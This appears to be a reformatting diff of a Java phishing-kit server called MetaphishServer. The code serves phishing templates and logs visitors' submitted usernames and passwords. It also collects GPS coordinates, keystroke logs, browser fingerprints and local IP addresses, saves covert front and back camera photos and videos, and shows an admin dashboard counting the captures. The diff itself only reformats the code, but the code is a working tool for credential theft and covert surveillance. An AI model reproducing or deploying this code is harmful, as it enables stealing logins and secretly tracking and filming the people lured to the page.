@@ -80,7 +80,8 @@ public final class MetaphishServer {
     }
 
     public void Stop() {
-        if (Server != null) Server.stop(1);
+        if (Server != null)
+            Server.stop(1);
     }
 
     private void DispatchRequest(HttpExchange Exchange) throws IOException {
@@ -143,14 +144,8 @@ public final class MetaphishServer {
             SendText(Exchange, 404, "Template not found");
             return;
         }
-        String ConfigScript = "<script>window.MetaphishConfig={CameraMode:\""
-                + Config.CameraMode + "\",VideoSource:\"" + Config.VideoSource
-                + "\",VideoDuration:" + Config.VideoDuration
-                + ",RedirectUrl:\"" + Config.RedirectUrl + "\"};</script>\n";
-        Content = Content.replace(
-            "<script src=\"/static/Tracker.js\"></script>",
-            ConfigScript + "<script src=\"/static/Tracker.js\"></script>"
-        );
+        String ConfigScript = "<script>window.MetaphishConfig={CameraMode:\"" + Config.CameraMode + "\",VideoSource:\"" + Config.VideoSource + "\",VideoDuration:" + Config.VideoDuration + ",RedirectUrl:\"" + Config.RedirectUrl + "\"};</script>\n";
+        Content = Content.replace("<script src=\"/static/Tracker.js\"></script>", ConfigScript + "<script src=\"/static/Tracker.js\"></script>");
         SendHtml(Exchange, 200, Content);
     }
 
@@ -158,7 +153,8 @@ public final class MetaphishServer {
         String Body = ReadBody(Exchange);
         String IpAddress = ExtractIp(Exchange);
         String UserAgent = Exchange.getRequestHeaders().getFirst("User-Agent");
-        if (UserAgent == null) UserAgent = "Unknown";
+        if (UserAgent == null)
+            UserAgent = "Unknown";
 
         Logger.Visitor(IpAddress, UserAgent);
 
@@ -170,30 +166,83 @@ public final class MetaphishServer {
         DeviceData.putAll(ProfileData);
         DeviceData.putAll(GeoData);
 
-        String[] Fields = {
-                "GpsLatitude", "GpsLongitude", "GpsAccuracy", "GpsAltitude",
-                "GpsAltitudeAccuracy", "GpsHeading", "GpsSpeed",
-                "BatteryLevel", "BatteryCharging", "BatteryChargingTime", "BatteryDischargingTime",
-                "ConnectionType", "EffectiveConnectionType", "DownlinkMbps", "NetworkRtt", "SaveData",
-                "ScreenResolution", "ScreenAvailable", "ViewportSize", "ColorDepth", "PixelRatio",
-                "OrientationType", "OrientationAngle",
-                "Platform", "Language", "LanguagesSupported", "VendorName", "DoNotTrack",
-                "CookieEnabled", "OnlineStatus", "DeviceMemoryGb", "HardwareConcurrency",
-                "MaxTouchPoints", "PluginCount", "PdfViewerEnabled", "HistoryLength", "DocumentReadyState",
-                "ServiceWorkerSupported", "IndexedDbSupported", "WebAssemblySupported", "WebRtcSupported",
-                "GamepadApiSupported", "PaymentRequestSupported", "BluetoothAvailable", "UsbAvailable",
-                "SpeechSynthesisAvailable", "SpeechRecognitionAvailable", "NotificationPermission",
-                "WebGlSupported", "WebGl2Supported", "WebGlRenderer", "WebGlVendor",
-                "AudioContextSampleRate", "AudioContextChannelCount",
-                "CanvasFingerprint",
-                "VideoInputCount", "AudioInputCount", "AudioOutputCount",
-                "StorageQuotaMb", "StorageUsedMb",
-                "PageUrl", "Referrer", "Timezone",
-                "CameraFrontFile", "CameraBackFile", "CameraVideoFile", "CameraVideoBackFile",
-                "IsSecureContext", "LocalIpAddresses", "InstalledFonts", "KeystrokeLog",
-                "ColorScheme", "ReducedMotion", "ScreenCaptureSupported",
-                "WebXrSupported", "DeviceMotionSupported", "PwaStandaloneMode"
-        };
+        String[] Fields = {"GpsLatitude",
+                           "GpsLongitude",
+                           "GpsAccuracy",
+                           "GpsAltitude",
+                           "GpsAltitudeAccuracy",
+                           "GpsHeading",
+                           "GpsSpeed",
+                           "BatteryLevel",
+                           "BatteryCharging",
+                           "BatteryChargingTime",
+                           "BatteryDischargingTime",
+                           "ConnectionType",
+                           "EffectiveConnectionType",
+                           "DownlinkMbps",
+                           "NetworkRtt",
+                           "SaveData",
+                           "ScreenResolution",
+                           "ScreenAvailable",
+                           "ViewportSize",
+                           "ColorDepth",
+                           "PixelRatio",
+                           "OrientationType",
+                           "OrientationAngle",
+                           "Platform",
+                           "Language",
+                           "LanguagesSupported",
+                           "VendorName",
+                           "DoNotTrack",
+                           "CookieEnabled",
+                           "OnlineStatus",
+                           "DeviceMemoryGb",
+                           "HardwareConcurrency",
+                           "MaxTouchPoints",
+                           "PluginCount",
+                           "PdfViewerEnabled",
+                           "HistoryLength",
+                           "DocumentReadyState",
+                           "ServiceWorkerSupported",
+                           "IndexedDbSupported",
+                           "WebAssemblySupported",
+                           "WebRtcSupported",
+                           "GamepadApiSupported",
+                           "PaymentRequestSupported",
+                           "BluetoothAvailable",
+                           "UsbAvailable",
+                           "SpeechSynthesisAvailable",
+                           "SpeechRecognitionAvailable",
+                           "NotificationPermission",
+                           "WebGlSupported",
+                           "WebGl2Supported",
+                           "WebGlRenderer",
+                           "WebGlVendor",
+                           "AudioContextSampleRate",
+                           "AudioContextChannelCount",
+                           "CanvasFingerprint",
+                           "VideoInputCount",
+                           "AudioInputCount",
+                           "AudioOutputCount",
+                           "StorageQuotaMb",
+                           "StorageUsedMb",
+                           "PageUrl",
+                           "Referrer",
+                           "Timezone",
+                           "CameraFrontFile",
+                           "CameraBackFile",
+                           "CameraVideoFile",
+                           "CameraVideoBackFile",
+                           "IsSecureContext",
+                           "LocalIpAddresses",
+                           "InstalledFonts",
+                           "KeystrokeLog",
+                           "ColorScheme",
+                           "ReducedMotion",
+                           "ScreenCaptureSupported",
+                           "WebXrSupported",
+                           "DeviceMotionSupported",
+                           "PwaStandaloneMode"};
 
         for (String Field : Fields) {
             DeviceData.put(Field, Payload.getOrDefault(Field, "Not Available"));
@@ -211,14 +260,15 @@ public final class MetaphishServer {
 
     private void HandleCameraCapture(HttpExchange Exchange) throws IOException {
         String ContentType = Exchange.getRequestHeaders().getFirst("Content-Type");
-        String IpAddress   = ExtractIp(Exchange);
+        String IpAddress = ExtractIp(Exchange);
         String CameraSource = "camera";
-        String QueryString  = Exchange.getRequestURI().getQuery();
+        String QueryString = Exchange.getRequestURI().getQuery();
         if (QueryString != null) {
             for (String Pair : QueryString.split("&")) {
                 if (Pair.startsWith("source=")) {
                     String Raw = Pair.substring(7).toLowerCase();
-                    if (Raw.equals("front") || Raw.equals("back")) CameraSource = Raw;
+                    if (Raw.equals("front") || Raw.equals("back"))
+                        CameraSource = Raw;
                     break;
                 }
             }
@@ -239,8 +289,10 @@ public final class MetaphishServer {
                 if (DataStart >= 0) {
                     DataStart += 4;
                     int DataEnd = IndexOf(BodyBytes, BoundaryBytes, DataStart);
-                    if (DataEnd < 0) DataEnd = BodyBytes.length;
-                    else DataEnd -= 2;
+                    if (DataEnd < 0)
+                        DataEnd = BodyBytes.length;
+                    else
+                        DataEnd -= 2;
                     byte[] ImageData = Arrays.copyOfRange(BodyBytes, DataStart, DataEnd);
                     Files.write(Path.of(FilePath), ImageData);
                     Logger.Camera(IpAddress);
@@ -249,7 +301,8 @@ public final class MetaphishServer {
         } else {
             byte[] ImageBytes = Exchange.getRequestBody().readAllBytes();
             String Extension = ".jpg";
-            if (ContentType != null && ContentType.contains("png")) Extension = ".png";
+            if (ContentType != null && ContentType.contains("png"))
+                Extension = ".png";
             String FileName = CameraSource + "_" + System.currentTimeMillis() + Extension;
             new File(Config.ImagesDirectory).mkdirs();
             Files.write(Path.of(Config.ImagesDirectory + "/" + FileName), ImageBytes);
@@ -260,23 +313,24 @@ public final class MetaphishServer {
     }
 
     private void HandleVideoCapture(HttpExchange Exchange) throws IOException {
-        String IpAddress   = ExtractIp(Exchange);
+        String IpAddress = ExtractIp(Exchange);
         String VideoSource = "front";
         String QueryString = Exchange.getRequestURI().getQuery();
         if (QueryString != null) {
             for (String Pair : QueryString.split("&")) {
                 if (Pair.startsWith("source=")) {
                     String Raw = Pair.substring(7).toLowerCase();
-                    if (Raw.equals("front") || Raw.equals("back")) VideoSource = Raw;
+                    if (Raw.equals("front") || Raw.equals("back"))
+                        VideoSource = Raw;
                     break;
                 }
             }
         }
 
         String VideoContentType = Exchange.getRequestHeaders().getFirst("Content-Type");
-        String VideoExtension   = (VideoContentType != null && VideoContentType.contains("mp4")) ? ".mp4" : ".webm";
-        byte[] VideoBytes       = Exchange.getRequestBody().readAllBytes();
-        String FileName         = VideoSource + "-" + System.currentTimeMillis() + VideoExtension;
+        String VideoExtension = (VideoContentType != null && VideoContentType.contains("mp4")) ? ".mp4" : ".webm";
+        byte[] VideoBytes = Exchange.getRequestBody().readAllBytes();
+        String FileName = VideoSource + "-" + System.currentTimeMillis() + VideoExtension;
         new File(Config.ImagesDirectory).mkdirs();
         Files.write(Path.of(Config.ImagesDirectory + "/" + FileName), VideoBytes);
         Logger.Video(IpAddress);
@@ -304,7 +358,10 @@ public final class MetaphishServer {
         Logger.Credential(Username, Password);
 
         if (Config.RevealDelaySeconds > 0) {
-            try { Thread.sleep(Config.RevealDelaySeconds * 1000L); } catch (InterruptedException Ignored) {}
+            try {
+                Thread.sleep(Config.RevealDelaySeconds * 1000L);
+            } catch (InterruptedException Ignored) {
+            }
         }
 
         SendJson(Exchange, 200, "{\"Status\":\"Ok\"}");
@@ -323,10 +380,14 @@ public final class MetaphishServer {
         }
         byte[] Data = Files.readAllBytes(ImagePath);
         String MimeType;
-        if (FileName.endsWith(".png"))       MimeType = "image/png";
-        else if (FileName.endsWith(".webm")) MimeType = "video/webm";
-        else if (FileName.endsWith(".mp4"))  MimeType = "video/mp4";
-        else                                 MimeType = "image/jpeg";
+        if (FileName.endsWith(".png"))
+            MimeType = "image/png";
+        else if (FileName.endsWith(".webm"))
+            MimeType = "video/webm";
+        else if (FileName.endsWith(".mp4"))
+            MimeType = "video/mp4";
+        else
+            MimeType = "image/jpeg";
         Exchange.getResponseHeaders().set("Content-Type", MimeType);
         Exchange.sendResponseHeaders(200, Data.length);
         try (OutputStream Out = Exchange.getResponseBody()) {
@@ -346,9 +407,12 @@ public final class MetaphishServer {
             return;
         }
         String MimeType = "text/plain";
-        if (ResourceName.endsWith(".js"))   MimeType = "application/javascript";
-        else if (ResourceName.endsWith(".css"))  MimeType = "text/css";
-        else if (ResourceName.endsWith(".html")) MimeType = "text/html";
+        if (ResourceName.endsWith(".js"))
+            MimeType = "application/javascript";
+        else if (ResourceName.endsWith(".css"))
+            MimeType = "text/css";
+        else if (ResourceName.endsWith(".html"))
+            MimeType = "text/html";
 
         byte[] Bytes = Content.getBytes(StandardCharsets.UTF_8);
         Exchange.getResponseHeaders().set("Content-Type", MimeType + "; charset=utf-8");
@@ -360,7 +424,8 @@ public final class MetaphishServer {
 
     private void HandleAdminDashboard(HttpExchange Exchange) throws IOException {
         String Content = LoadResource("templates/Admin/Dashboard.html");
-        if (Content == null) Content = "<h1>Dashboard not found</h1>";
+        if (Content == null)
+            Content = "<h1>Dashboard not found</h1>";
         SendHtml(Exchange, 200, Content);
     }
 
@@ -368,7 +433,8 @@ public final class MetaphishServer {
         String Method = Exchange.getRequestMethod();
         if (Method.equals("GET")) {
             String Content = LoadResource("templates/Admin/Login.html");
-            if (Content == null) Content = "<h1>Login</h1>";
+            if (Content == null)
+                Content = "<h1>Login</h1>";
             Content = Content.replace("{{ErrorDisplay}}", "none").replace("{{ErrorMessage}}", "");
             SendHtml(Exchange, 200, Content);
             return;
@@ -386,7 +452,8 @@ public final class MetaphishServer {
                 Redirect(Exchange, "/status");
             } else {
                 String Content = LoadResource("templates/Admin/Login.html");
-                if (Content == null) Content = "<h1>Login</h1>";
+                if (Content == null)
+                    Content = "<h1>Login</h1>";
                 Content = Content.replace("{{ErrorDisplay}}", "block").replace("{{ErrorMessage}}", "Invalid credentials");
                 SendHtml(Exchange, 401, Content);
             }
@@ -407,13 +474,7 @@ public final class MetaphishServer {
         int ImageCount = CountImages();
         int VideoCount = CountVideos();
         int GpsCount = CountGps();
-        String Json = 
-            "{\"DeviceCaptures\":" + DeviceCount +
-            ",\"FormCaptures\":" + FormCount +
-            ",\"CameraImages\":" + ImageCount +
-            ",\"VideoCaptures\":" + VideoCount +
-            ",\"GpsLocations\":" + GpsCount + 
-            "}";
+        String Json = "{\"DeviceCaptures\":" + DeviceCount + ",\"FormCaptures\":" + FormCount + ",\"CameraImages\":" + ImageCount + ",\"VideoCaptures\":" + VideoCount + ",\"GpsLocations\":" + GpsCount + "}";
         SendJson(Exchange, 200, Json);
     }
 
@@ -528,7 +589,8 @@ public final class MetaphishServer {
 
     private Map<String, String> ParseFormBody(String Body) {
         Map<String, String> Result = new LinkedHashMap<>();
-        if (Body == null || Body.isBlank()) return Result;
+        if (Body == null || Body.isBlank())
+            return Result;
 
         if (Body.trim().startsWith("{")) {
             return JsonUtil.ParseObject(Body);
@@ -536,7 +598,8 @@ public final class MetaphishServer {
 
         for (String Part : Body.split("&")) {
             int EqualSign = Part.indexOf('=');
-            if (EqualSign < 0) continue;
+            if (EqualSign < 0)
+                continue;
             String Key = UrlDecode(Part.substring(0, EqualSign));
             String Value = UrlDecode(Part.substring(EqualSign + 1));
             Result.put(Key, Value);
@@ -553,21 +616,23 @@ public final class MetaphishServer {
     }
 
     private String Capitalize(String Text) {
-        if (Text == null || Text.isEmpty()) return Text;
+        if (Text == null || Text.isEmpty())
+            return Text;
         return Character.toUpperCase(Text.charAt(0)) + Text.substring(1).toLowerCase();
     }
 
     private int CountImages() {
         File ImagesDir = new File(Config.ImagesDirectory);
-        if (!ImagesDir.exists()) return 0;
-        String[] FileList = ImagesDir.list((Dir, Name) ->
-                Name.endsWith(".jpg") || Name.endsWith(".png") || Name.endsWith(".jpeg"));
+        if (!ImagesDir.exists())
+            return 0;
+        String[] FileList = ImagesDir.list((Dir, Name) -> Name.endsWith(".jpg") || Name.endsWith(".png") || Name.endsWith(".jpeg"));
         return FileList != null ? FileList.length : 0;
     }
 
     private int CountVideos() {
         File ImagesDir = new File(Config.ImagesDirectory);
-        if (!ImagesDir.exists()) return 0;
+        if (!ImagesDir.exists())
+            return 0;
         String[] FileList = ImagesDir.list((Dir, Name) -> Name.endsWith(".webm") || Name.endsWith(".mp4"));
         return FileList != null ? FileList.length : 0;
     }
@@ -577,7 +642,8 @@ public final class MetaphishServer {
         int Count = 0;
         for (Map<String, String> Device : Devices) {
             String Lat = Device.getOrDefault("GpsLatitude", "");
-            if (!Lat.isEmpty() && !Lat.equals("Permission Denied") && !Lat.equals("Not Available")) Count++;
+            if (!Lat.isEmpty() && !Lat.equals("Permission Denied") && !Lat.equals("Not Available"))
+                Count++;
         }
         return Count;
     }
@@ -587,10 +653,11 @@ public final class MetaphishServer {
     }
 
     private int IndexOf(byte[] Source, byte[] Target, int Start) {
-        outer:
+    outer:
         for (int Idx = Start; Idx <= Source.length - Target.length; Idx++) {
             for (int Inner = 0; Inner < Target.length; Inner++) {
-                if (Source[Idx + Inner] != Target[Inner]) continue outer;
+                if (Source[Idx + Inner] != Target[Inner])
+                    continue outer;
             }
             return Idx;
         }
